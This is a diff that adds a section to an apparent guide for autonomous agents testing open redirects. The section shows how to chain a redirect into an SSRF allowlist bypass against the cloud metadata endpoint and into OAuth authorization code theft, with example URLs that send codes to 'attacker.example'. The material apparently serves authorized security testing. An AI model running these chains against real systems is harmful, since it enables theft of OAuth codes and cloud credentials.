@@ -121,6 +121,32 @@ Open redirects enable phishing, OAuth/OIDC code and token theft, and allowlist b
 1. Server-side link unfurler fetches `https://trusted.example/out?u=http://169.254.169.254/latest/meta-data`
 2. Redirect follows to metadata; confirm via timing/headers
 
+## Autonomous Metis Tool Orchestration for Open Redirect
+
+In mature bug bounty and enterprise programs, open redirects submitted in isolation are routinely classified as Low or Informational. To achieve High/Critical impact, autonomous agents must record primitives and synthesize attack chains.
+
+### 1. Blackboard Primitive Recording
+- When an unvalidated redirect is verified in Caido:
+  - Record the primitive immediately:
+    ```json
+    record_primitive(
+      primitive_type="open_redirect",
+      endpoint="/oauth/callback",
+      details={"parameter": "return_to", "payload": "//attacker.example"}
+    )
+    ```
+
+### 2. Autonomous Attack Chain Synthesis
+- Call `synthesize_attack_chains()` to evaluate two primary enterprise escalation pathways:
+  - **SSRF Allowlist Bypass**: If a document importer, webhook validator, or PDF renderer only allows `https://target.com/*`, pass the open redirect URL `https://target.com/redirect?url=http://169.254.169.254/latest/meta-data/`. Many backend HTTP clients follow 301/302 redirects across hosts without re-applying the domain filter.
+  - **OAuth Authorization Code Interception**: If an OAuth client allows subpaths or loose regex matching on `redirect_uri=https://target.com/oauth/callback*`, chain the open redirect:
+    `redirect_uri=https://target.com/oauth/callback?next=https://attacker.example/log`.
+    The IdP delivers the secret `code=` to the trusted redirector, which forwards the code in query params or fragment to the attacker.
+
+### 3. Out-of-Band Callback Verification
+- Set up an OAST listener via `configure_callback_endpoint(protocol="http")`.
+- Route the chained redirect through the listener and verify receipt of incoming parameters via `check_callback_hits(token)`.
+
 ## Testing Methodology
 
 1. **Inventory surfaces** - Login/logout, password reset, SSO/OAuth flows, payment gateways, email links
